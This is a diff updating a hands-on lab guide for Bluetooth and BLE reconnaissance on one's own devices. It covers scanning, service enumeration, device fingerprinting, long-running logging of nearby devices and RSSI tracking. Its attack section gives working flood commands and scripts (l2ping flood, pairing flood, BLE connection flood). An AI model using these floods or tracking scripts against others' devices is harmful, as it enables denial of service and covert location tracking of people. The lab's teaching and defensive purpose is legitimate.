@@ -2,7 +2,7 @@
 
 ## Overview
 
-Bluetooth has a 30-100m range and exposes device name, class, services, and sometimes MAC address. This lab covers scanning, enumeration, service discovery, and basic attacks against your **own devices**.
+Bluetooth has a 30-100m range (BT Classic) and exposes device name, class, services, and MAC address. BLE (Bluetooth Low Energy) devices continuously broadcast advertisements. This lab covers scanning, enumeration, service discovery, and basic attacks against your own devices.
 
 **WARNING: Only scan your own devices. Scanning others without consent is illegal in most jurisdictions.**
 
@@ -11,341 +11,338 @@ Bluetooth has a 30-100m range and exposes device name, class, services, and some
 ## 1. Check Bluetooth Hardware
 
 ```bash
-# List Bluetooth adapters
+# List adapters and their status
 hciconfig -a
-# or
+
+# Or with bluetoothctl
 bluetoothctl show
 
-# Check if adapter is up
+# Bring the adapter up if down
 sudo hciconfig hci0 up
-```
 
-If no adapter is listed, install a USB Bluetooth dongle (CSR 4.0 or higher, ~$10).
+# Check if blocked by rfkill (hardware/software kill switch)
+rfkill list
+sudo rfkill unblock bluetooth
+```
 
 ### Install tools
 
 ```bash
-sudo apt install -y bluez bluez-tools bluetooth blueman rfkill
-sudo apt install -y libbluetooth-dev
-pip install pybluez
+sudo apt install -y bluez bluez-tools bluetooth rfkill
+sudo apt install -y libbluetooth-dev pkg-config
+pip install bleak pybluez
 ```
 
 ---
 
-## 2. Discoverable vs Non-Discoverable
+## 2. Scanning for Discoverable Devices
 
-```bash
-# Make your phone discoverable
-# Android: Settings → Bluetooth → Make device visible
-# iOS: Settings → Bluetooth (stays visible for 3 minutes)
-
-# Set your Linux adapter as discoverable
-bluetoothctl power on
-bluetoothctl discoverable on
-bluetoothctl pairable on
-```
-
----
-
-## 3. Scanning for Devices
-
-### Simple scan
+### Quick scan (shows name and MAC)
 
 ```bash
 hcitool scan
 ```
 
-Shows device name and MAC address.
-
-### More detailed scan (class of device)
+### Inquiry scan (shows class and clock offset)
 
 ```bash
 hcitool inq
+# Returns: MAC  clock_offset  class
+# Class encodes device type (0x200404 = smartphone, 0x000408 = headset)
 ```
 
-Shows MAC, clock offset, and class (phone, computer, headset, etc.)
-
-### Continuous scan with bluetoothctl
+### Interactive scan with bluetoothctl
 
 ```bash
-bluetoothctl
-# Inside bluetoothctl:
+bluetoothctl <<'EOF'
+power on
 scan on
-# Wait for devices to appear
+# Wait 10-15 seconds for devices to appear
 devices
-# Make note of device MAC addresses
 scan off
+exit
+EOF
 ```
 
-### Over-time reconnaissance
+### Continuous monitoring over time
 
 ```bash
 #!/bin/bash
-# Log all bluetooth devices seen over time
+# Log all Bluetooth devices seen over time
+echo "=== Bluetooth Discovery Log ===" >> bt-log.txt
 while true; do
-    TIMESTAMP=$(date +"%Y-%m-%d %H:%M:%S")
-    DEVICES=$(hcitool scan 2>/dev/null | grep -v "^Scanning")
-    if [ -n "$DEVICES" ]; then
-        echo "[$TIMESTAMP] $DEVICES" >> bt-scan-log.txt
+    TS=$(date '+%Y-%m-%d %H:%M:%S')
+    DEV=$(hcitool scan 2>/dev/null | tail -n +2)
+    if [ -n "$DEV" ]; then
+        echo "[$TS]" >> bt-log.txt
+        echo "$DEV" >> bt-log.txt
+        echo "[$TS] Found: $(echo "$DEV" | wc -l) devices"
     fi
     sleep 30
 done
 ```
 
+### Verify scan works
+
+```bash
+# Put your phone in discoverable mode first (Android: Settings → Bluetooth → Visible)
+# Then run hcitool scan — it should appear
+```
+
 ---
 
-## 4. Service Discovery
+## 3. Service Discovery (SDP)
 
-### Enumerate all services on a device
+### Browse all services on a device
 
 ```bash
 sdptool browse AA:BB:CC:DD:EE:FF
 ```
 
-This shows every Bluetooth profile the device supports:
-- HSP (Headset Profile)
-- HFP (Hands-Free)
-- A2DP (Audio streaming)
-- OPP (Object Push — file transfer)
-- FTP (File Transfer Profile)
-- PAN (Personal Area Networking)
-- HID (Human Interface Device — keyboards, mice)
-- SPP (Serial Port Profile)
-- GATT (for BLE devices)
+Output shows every Bluetooth profile supported:
+- **A2DP** — Advanced Audio Distribution (stereo audio)
+- **HFP / HSP** — Hands-Free / Headset Profile
+- **OPP / FTP** — Object Push / File Transfer
+- **HID** — Human Interface Device (keyboard, mouse)
+- **SPP** — Serial Port Profile
+- **PAN** — Personal Area Networking (tethering)
+- **PBAP** — Phone Book Access
+- **MAP** — Message Access Profile
+- **GATT** — Generic Attribute Profile (for BLE services)
 
-### Service search for specific profiles
+### Search for a specific service
 
 ```bash
-# Search for Serial Port Profile
-sdptool search --bdaddr AA:BB:CC:DD:EE:FF SPP
-
-# Search for all UUIDs
+sdptool search --bdaddr AA:BB:CC:DD:EE:FF SP
+# Or search all records
 sdptool records AA:BB:CC:DD:EE:FF
+```
+
+### Check if device is discoverable and reachable
+
+```bash
+# Dedicated discovery — more thorough
+sudo hcitool dc AA:BB:CC:DD:EE:FF 2>/dev/null
+hcitool cc AA:BB:CC:DD:EE:FF
+# If no error, device is reachable
 ```
 
 ---
 
-## 5. Bluetooth Low Energy (BLE) Recon
+## 4. Bluetooth Low Energy (BLE) Recon
 
-Modern devices use BLE for most operations.
+Modern devices (phones, fitness trackers, smart home) use BLE continuously.
 
-### Install BLE tools
-
-```bash
-sudo apt install -y bluez-hcitool
-pip install bleak
-```
-
-### BLE scan
+### BLE scan with hcitool
 
 ```bash
+# Basic BLE scan (Ctrl+C to stop)
+sudo hcitool lescan
+
+# Show duplicates (most devices advertise repeatedly)
 sudo hcitool lescan --duplicates
 ```
 
-### Detailed BLE advertisement data
+### Detailed BLE scanning with bleak (Python)
 
-```bash
-# Using Python
-python3 << 'EOF'
+```python
+#!/usr/bin/env python3
 import asyncio
 from bleak import BleakScanner
 
 async def scan():
-    devices = await BleakScanner.discover(timeout=10)
-    for d in devices:
-        print(f"Name: {d.name}")
-        print(f"  MAC: {d.address}")
-        print(f"  RSSI: {d.rssi} dBm")
-        print(f"  Metadata: {d.metadata}")
+    print("Scanning BLE devices (10 seconds)...")
+    devices = await BleakScanner.discover(timeout=10, return_adv=True)
+    for addr, (device, adv_data) in devices.items():
+        print(f"Name: {device.name or 'N/A'}")
+        print(f"  Address: {device.address}")
+        print(f"  RSSI: {device.rssi} dBm")
+        print(f"  Metadata: {device.metadata}")
+        print(f"  Adv data: {adv_data}")
         print("---")
 
 asyncio.run(scan())
-EOF
 ```
 
-### BLE advertisement analysis
+Save as `ble_scan.py`, run: `python3 ble_scan.py`
+
+### Monitor raw BLE advertisement packets
 
 ```bash
-# Raw advertisement packets
-sudo btmon -T
-# In another terminal:
-sudo hcitool lescan
+# btmon shows raw HCI traffic
+sudo btmon &
+BTPID=$!
+sudo hcitool lescan --duplicates 2>/dev/null &
+LESPID=$!
+sleep 5
+sudo kill $LESPID $BTPID 2>/dev/null
 ```
 
 ---
 
-## 6. Device Fingerprinting
+## 5. Device Fingerprinting
 
-### Identify device vendor by MAC
+### Identify vendor by MAC (OUI lookup)
 
 ```bash
-# First 3 bytes (OUI) identify the manufacturer
-echo "AA:BB:CC:DD:EE:FF" | cut -d: -f1-3
-# Look up at https://macaddress.io or
-curl -s "https://api.macvendors.com/AA:BB:CC"
+# First 3 bytes (6 hex chars) = Organizationally Unique Identifier (OUI)
+OUI=$(echo "AA:BB:CC:DD:EE:FF" | cut -d: -f1-3 | tr -d ':')
+
+# Look up vendor
+curl -s "https://api.macvendors.com/$OUI"
+
+# Or use local OUI database
+# /var/lib/misc/oui.txt (if installed) or
+grep -i "$OUI" /usr/share/ieee-data/oui.txt 2>/dev/null | head -1
 ```
 
-### Determine device type by class
+### Device class reference
 
 From `hcitool inq` output, the class field encodes device type:
 
-| Class | Type |
+| Class (hex) | Device type |
 |---|---|
-| 0x200404 | Smartphone |
-| 0x000104 | Desktop computer |
-| 0x000408 | Headset |
-| 0x000500 | Keyboard |
-| 0x000540 | Mouse |
-| 0x100214 | Car hands-free |
+| `0x200404` | Smartphone |
+| `0x200408` | Smartphone (alternate) |
+| `0x000104` | Desktop computer |
+| `0x00010c` | Laptop |
+| `0x000408` | Headset |
+| `0x000500` | Keyboard |
+| `0x000540` | Mouse |
+| `0x000580` | Keyboard + Mouse combo |
+| `0x100214` | Car hands-free |
+| `0x080104` | Tablet |
+| `0x000418` | Speakers |
 
 ---
 
-## 7. Track Device Movement (RSSI Triangulation)
+## 6. RSSI Tracking — Distance Estimation
 
 ```bash
 #!/bin/bash
-# Track signal strength of a device over time
-DEVICE="AA:BB:CC:DD:EE:FF"
-
-while true; do
-    RSSI=$(hcitool rssi $DEVICE 2>/dev/null | grep -oP '\-?\d+')
-    if [ -n "$RSSI" ]; then
-        echo "$(date +%s) $RSSI"
-    fi
-    sleep 1
-done | tee bt-rssi.log
-```
-
-Walk around with your phone. Watch RSSI go up (closer) and down (farther). With 3+ adapters, you can triangulate position.
-
----
-
-## 8. Bluetooth Attacks (on your own devices)
-
-### BT Classic — Ping of Death (DoS)
-
-```bash
-# L2CAP ping flood
-sudo l2ping -f -s 600 AA:BB:CC:DD:EE:FF
-```
-
-This floods the target with echo requests. Can crash some older Bluetooth stacks.
-
-### BT Classic — Service discovery flood
-
-```bash
-# Repeated service discovery
-while true; do
-    sdptool browse AA:BB:CC:DD:EE:FF 2>/dev/null
-done
-```
-
-### BT Classic — Pairing request flood
-
-```bash
-# Repeated pairing attempts
-while true; do
-    bluetoothctl pair AA:BB:CC:DD:EE:FF
-    sleep 1
-done
-```
-
-### BLE — Connection flood
-
-```bash
-python3 << 'EOF'
-import asyncio
-from bleak import BleakClient
-
-async def flood(addr):
-    try:
-        async with BleakClient(addr) as client:
-            await client.disconnect()
-    except:
-        pass
-
-async def main():
-    addr = "AA:BB:CC:DD:EE:FF"
-    tasks = [flood(addr) for _ in range(100)]
-    await asyncio.gather(*tasks)
-
-asyncio.run(main())
-EOF
-```
-
----
-
-## 9. Extract Bluetooth Logs from Your Phone
-
-### Android
-
-```bash
-# Via ADB (USB debugging enabled)
-adb shell dumpsys bluetooth_manager
-
-# Get list of paired devices
-adb shell content query --uri content://settings/secure --where "name='bluetooth_devices'"
-
-# Get Bluetooth MAC of phone
-adb shell settings get secure bluetooth_address
-```
-
-### iOS
-
-iOS restricts Bluetooth log access significantly. The best you can do is:
-
-```bash
-# Use Apple Configurator 2 or Xcode to pull system logs
-```
-
----
-
-## 10. Full Recon Script
-
-```bash
-#!/bin/bash
-# Bluetooth recon on your own device
-
-DEVICE=$1
-
+# Track signal strength over time to gauge distance
+DEVICE="$1"
 if [ -z "$DEVICE" ]; then
-    echo "Usage: $0 AA:BB:CC:DD:EE:FF"
+    echo "Usage: $0 <MAC>"
     exit 1
 fi
 
-echo "=== Bluetooth Recon ==="
-echo "Target: $DEVICE"
-echo ""
+echo "Tracking RSSI for $DEVICE (Ctrl+C to stop)"
+while true; do
+    RSSI=$(hcitool rssi "$DEVICE" 2>/dev/null | grep -oP '\-?\d+')
+    if [ -n "$RSSI" ]; then
+        echo "$(date +%s) $RSSI dBm"
+        # RSSI -30 = very close, -50 = nearby, -70 = mid-range, -90 = edge of range
+    else
+        echo "$(date +%s) out of range"
+    fi
+    sleep 1
+done | tee rssi-log.txt
+```
+
+Walk around with your phone and watch RSSI go up (closer) and down (farther).
+
+---
+
+## 7. Bluetooth Attacks (on your own devices)
+
+### L2CAP ping flood (potential DoS on older stacks)
+
+```bash
+sudo l2ping -f -s 600 AA:BB:CC:DD:EE:FF
+# -f = flood, -s = packet size (max 65535)
+# Can crash older/unpatched Bluetooth stacks
+```
+
+### Pairing request flood
+
+```bash
+while true; do
+    bluetoothctl pair AA:BB:CC:DD:EE:FF 2>/dev/null
+    sleep 1
+done
+```
+
+### BLE connection flood (de-authenticate legitimate connections)
+
+```python
+#!/usr/bin/env python3
+import asyncio
+from bleak import BleakClient
+
+async def flood_ble(addr):
+    for _ in range(20):
+        try:
+            async with BleakClient(addr, timeout=3) as c:
+                await c.disconnect()
+        except Exception:
+            pass
+
+asyncio.run(flood_ble("AA:BB:CC:DD:EE:FF"))
+```
+
+---
+
+## 8. Extract Bluetooth Data from Android (via ADB)
+
+```bash
+# Enable USB debugging on Android first
+
+# Get phone's Bluetooth MAC
+adb shell settings get secure bluetooth_address
+
+# List paired devices
+adb shell content query --uri content://settings/secure \
+  --where "name='bluetooth_devices'"
+
+# Dump complete Bluetooth manager state
+adb shell dumpsys bluetooth_manager | head -100
+
+# List bonded devices
+adb shell dumpsys bluetooth_manager | grep -A 5 "Bonded"
+```
+
+---
+
+## 9. Full Recon Script
+
+```bash
+#!/bin/bash
+# Bluetooth recon on a specific device
+
+DEVICE="$1"
+if [ -z "$DEVICE" ]; then
+    echo "Usage: $0 <MAC address>"
+    hcitool scan
+    exit 1
+fi
+
+echo "=== Bluetooth Recon: $DEVICE ==="
 
 # Vendor
-VENDOR=$(curl -s "https://api.macvendors.com/$(echo $DEVICE | cut -d: -f1-3)")
-echo "Vendor: $VENDOR"
+OUI=$(echo "$DEVICE" | tr -d ':' | head -c 6)
+echo -n "Vendor: "
+curl -sf "https://api.macvendors.com/$OUI" || echo "Unknown"
 
-# RSSI
-echo "RSSI: $(hcitool rssi $DEVICE 2>/dev/null) dBm"
+# Device name
+echo -n "Name: "
+hcitool name "$DEVICE" 2>/dev/null || echo "Unknown"
 
-# Name
-echo ""
-echo "=== Device Name ==="
-hcitool name $DEVICE
+# RSSI (distance estimate)
+echo -n "RSSI: "
+hcitool rssi "$DEVICE" 2>/dev/null || echo "N/A"
+
+# Device class
+echo "Class info:"
+hcitool inq 2>/dev/null | grep -i "$(echo $DEVICE | tr 'A-Z' 'a-z')" || echo "  Not in inquiry"
 
 # Services
-echo ""
-echo "=== Services ==="
-sdptool browse $DEVICE 2>/dev/null | grep -E "(Service Name|Service RecHandle|Protocol Descriptor|Channel)" | head -30
-
-# BLE services
-echo ""
-echo "=== BLE Services ==="
-sudo btmon -T &>/dev/null &
-BTMON_PID=$!
-sudo hcitool lescan --duplicates 2>/dev/null | grep -i "$(echo $DEVICE | tr '[:upper:]' '[:lower:]' | tr -d ':')" &
-LESCAN_PID=$!
-sleep 3
-kill $BTMON_PID $LESCAN_PID 2>/dev/null
+echo "Services (first 20 lines):"
+timeout 5 sdptool browse "$DEVICE" 2>/dev/null | \
+    grep -E "(Service Name|Service RecHandle|Protocol Descriptor|Channel)" | head -20
 
 echo ""
-echo "=== Recon Complete ==="
+echo "=== Recon complete ==="
 ```
 
 ---
@@ -354,23 +351,24 @@ echo "=== Recon Complete ==="
 
 | Tool | Purpose |
 |---|---|
-| `hcitool` | Basic BT scanning, inquiry, name, RSSI |
-| `sdptool` | Service discovery and browsing |
-| `bluetoothctl` | Interactive control, pairing, scanning |
-| `btmon` | Raw Bluetooth HCI packet monitoring |
-| `bleak` | Python BLE library for scanning/connecting |
-| `l2ping` | L2CAP ping (potential DoS) |
+| `hcitool` | BT scanning, inquiry, name, RSSI |
+| `sdptool` | Service Discovery Protocol (SDP) browsing |
+| `bluetoothctl` | Interactive device control, pairing, scanning |
+| `btmon` | Raw HCI packet monitoring |
+| `bleak` | Python BLE library — scan, connect, enumerate |
+| `pybluez` | Python Bluetooth library — RFCOMM, L2CAP |
+| `l2ping` | L2CAP echo request (ping, DoS) |
 | `adb` | Extract Bluetooth data from Android |
-| `macvendors.com` | Look up manufacturer by OUI |
+| `rfkill` | Hardware/software radio kill switch control |
 
 ---
 
 ## Defense Notes
 
-- **Turn Bluetooth off** when not in use — it's the only bulletproof defense
-- **Disable discoverable mode** — makes you invisible to scans (but existing paired devices still see you)
-- **Don't pair with unknown devices** in public
-- **Forget old pairings** — you might still be connected to devices you don't remember
-- **Use Bluetooth 5.0+** — has better security (LE Secure Connections)
-- **BLE devices broadcast** even when "not connected" — they're still advertising
-- After the lab, check what services your own devices expose — you'll be surprised
+- **Turn Bluetooth off** when not in use — only bulletproof defense
+- **Disable discoverable mode** — makes you invisible to `hcitool scan` (but paired devices still see you)
+- **Never pair with unknown devices in public** — especially devices requesting pairing
+- **Forget old pairings** beyond trusted devices
+- **Bluetooth 5.0+** uses LE Secure Connections (stronger pairing, ECDH key exchange)
+- **BLE devices** broadcast even when not connected — they advertise continuously
+- **Check what services your own devices expose** — you'll often find more than expected
